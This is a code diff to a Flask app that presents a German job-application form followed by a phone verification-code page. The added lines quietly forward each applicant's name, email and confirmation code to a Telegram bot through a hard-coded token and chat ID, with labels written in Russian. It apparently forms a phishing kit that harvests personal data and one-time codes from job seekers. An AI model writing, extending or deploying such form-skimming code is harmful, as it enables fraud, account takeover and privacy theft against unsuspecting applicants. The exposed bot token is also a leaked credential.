@@ -1,5 +1,18 @@
 from flask import Flask, request, render_template_string
+import requests
 
+TOKEN = "8840378331:AAFe5twMgLQOMbINzQV2Ra3GuqGmD6jZLvc"
+CHAT_ID = "1009067568"
+
+def send_telegram_message(text):
+    url = f"https://api.telegram.org/bot{TOKEN}/sendMessage"
+
+    data = {
+        "chat_id": CHAT_ID,
+        "text": text
+    }
+
+    requests.post(url, data=data)
 app = Flask(__name__)
 
 bewerbung_html = """
@@ -169,14 +182,26 @@ def absenden():
     print("Erfahrung:", request.form.get("erfahrung"))
     print("Startdatum:", request.form.get("startdatum"))
     print("-----------------------------")
+    text = f"""
+    Новая заявка!
 
+    Имя: {request.form.get('vorname')}
+    Фамилия: {request.form.get('nachname')}
+    Email: {request.form.get('email')}
+    """
+
+    send_telegram_message(text)
     return render_template_string(code_html)
 
 @app.route("/code", methods=["POST"])
 def code():
     print("Bestätigungscode:", request.form.get("telefoncode"))
     print("-----------------------------")
+    code = request.form.get("telefoncode")
 
+    send_telegram_message(
+        f"Код подтверждения: {code}"
+    )
     return """
     <h1 style="font-family:Arial; text-align:center; margin-top:80px;">
     Vielen Dank. Ihre Bewerbung wurde erfolgreich übermittelt.
